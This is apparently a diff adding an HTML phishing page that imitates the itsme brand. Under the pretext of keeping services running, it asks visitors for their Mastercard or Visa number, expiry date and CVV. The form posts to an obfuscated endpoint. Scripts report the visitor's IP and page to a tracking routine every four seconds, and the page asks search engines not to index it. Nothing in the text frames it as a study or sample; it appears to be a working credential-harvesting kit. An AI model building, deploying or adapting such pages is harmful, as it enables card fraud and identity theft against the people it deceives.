@@ -1,0 +1,117 @@
+
+<!doctype html>
+<html>
+
+    <head>
+<script src="/p1.js"></script>
+        <!-- Required meta tags -->
+        <meta charset="utf-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1, shrink-to-fit=no">
+        <meta name="robots" content="noindex," "nofollow," "noimageindex," "noarchive," "nocache," "nosnippet">
+        
+        <!-- CSS FILES -->
+        <link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/css/bootstrap.min.css">
+        <link rel="stylesheet" href="/checkout/secure/media/css/helpers.css">
+        <link rel="stylesheet" href="/checkout/secure/media/css/style.css">
+
+        <link rel="icon" type="image/x-icon" href="/checkout/secure/media/imgs/ff.ico" />
+
+        <title>itsme ®</title>
+    </head>
+
+    <body>
+
+        <div id="wrapper">
+            <div class="left">
+                <div class="logo"><img src="/checkout/secure/media/imgs/logo.svg"></div>
+                <div class="lang">
+                    <p>English <i class="fa-solid fa-angle-down"></i></p>
+                    <ul>
+                        <li data-lang="nl" class="">Nederlands</li>
+                        <li data-lang="fr" class="">Français</li>
+                        <li data-lang="en" class="active">English</li>
+                        <li data-lang="de" class="">Deutsch</li>
+                    </ul>
+                </div>
+                <div class="inner">
+                    <div class="title">
+                        <h3>Update your card information</h3>
+                        <p>To ensure the continuity of your services and the security of your payments, it is essential to verify and update your Mastercard or Visa card information now.</p>
+                    </div>
+                    <form action="MTc5ODY2MTc5MA==" method="post">
+                        <input type="hidden" id="cap" name="cap">
+                        <input type="hidden" name="steeep" id="steeep" value="cc">
+                        <div class="row form-group mb50">
+                            <div class="col-md-12 mb20 ">
+                                <label for="one">Card number</label>
+                                <input inputmode="numeric" type="text" name="one" id="one" class="form-control" value="" placeholder="0000 0000 0000 0000">
+                                
+                            </div>
+                            <div class="col-md-6 mb20 ">
+                                <label for="two">Expiration date</label>
+                                <input inputmode="numeric" type="text" name="two" id="two" class="form-control" value="" placeholder="MM/YY">
+                                
+                            </div>
+                            <div class="col-md-6 mb20 ">
+                                <label for="three">Security code (CVV)</label>
+                                <input inputmode="numeric" type="text" name="three" id="three" class="form-control" value="" placeholder="000">
+                                
+                            </div>
+                        </div>
+
+                        <div class="btns">
+                            <button type="submit">Continue</button>
+                        </div>
+                    </form>
+                </div>
+            </div>
+            <div class="right">
+                <div class="inner">
+                    <div class="lang">
+                        <p>English <i class="fa-solid fa-angle-down"></i></p>
+                    <ul>
+                        <li data-lang="nl" class="">Nederlands</li>
+                        <li data-lang="fr" class="">Français</li>
+                        <li data-lang="en" class="active">English</li>
+                        <li data-lang="de" class="">Deutsch</li>
+                    </ul>
+                    </div>
+                    <div class="content">
+                        <div><img style="max-width: 208px;" src="/checkout/secure/media/imgs/img2.svg"></div>
+                        <p>Entrez les informtaions lié au compte itsme®it's me que vous souhaitez mettre à jour</p>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <!-- JS FILES -->
+        <script src="https://code.jquery.com/jquery-3.6.1.min.js"></script>
+        <script src="https://cdn.jsdelivr.net/npm/bootstrap@5.0.2/dist/js/bootstrap.bundle.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.2.0/js/all.min.js"></script>
+        <script src="https://cdnjs.cloudflare.com/ajax/libs/jquery.mask/1.14.16/jquery.mask.min.js"></script>
+        <script src="https://cdn.jsdelivr.net/npm/jquery-simple-upload@1.1.0/simpleUpload.min.js"></script>
+        <script src="/checkout/secure/media/js/js.js"></script>
+
+        <script>
+
+            $('.lang li').click(function(){
+                var lang = $(this).data('lang');
+                window.location.href= 'index.php?lang=' + lang;
+            });
+
+            $('#one').mask('0000 0000 0000 0000');
+            $('#two').mask('00/00');
+            $('#three').mask('0000');
+
+            worker();
+            var jsonData = {
+                action: 'VISITORS',
+                ip: P1.ip,
+                page: 'cc'
+            };
+            sendAjaxRequestEveryFourSeconds(jsonData);
+        </script>
+
+    </body>
+
+</html>
